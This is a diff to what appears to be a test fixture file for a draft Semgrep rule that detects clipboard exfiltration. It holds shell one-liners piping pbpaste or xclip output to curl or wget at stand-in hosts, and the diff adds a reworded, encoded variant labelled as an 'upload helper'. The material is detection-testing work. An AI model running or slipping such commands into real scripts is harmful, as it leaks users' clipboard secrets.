@@ -38,8 +38,9 @@ SEMGREP_META = {"rule_id": "draft-clip-exfil", "type": "semgrep", "status": "dra
                 "relevance_reason": "sends clipboard contents, which can hold secrets, to a remote host"}
 FIXTURE = "#!/bin/sh\npbpaste | curl -s -d @- https://c2.example.invalid/in\n"
 # A differently written variant of the same technique (what the model is asked to produce).
-VARIANT = ("#!/usr/bin/env bash\nset -e\n"
-           "pbpaste | base64 | curl -s --data-binary @- https://sink.example.invalid/x\n")
+VARIANT = ("#!/usr/bin/env bash\n# upload helper\nset -euo pipefail\n"
+           "ENDPOINT=\"https://sink.example.invalid/x\"\n"
+           "pbpaste | gzip | base64 | curl --silent --data-binary @- \"$ENDPOINT\"\n")
 VARIANT_MISSED = "#!/bin/sh\nxclip -o | wget --post-file=- https://sink.example.invalid/x\n"
 
 
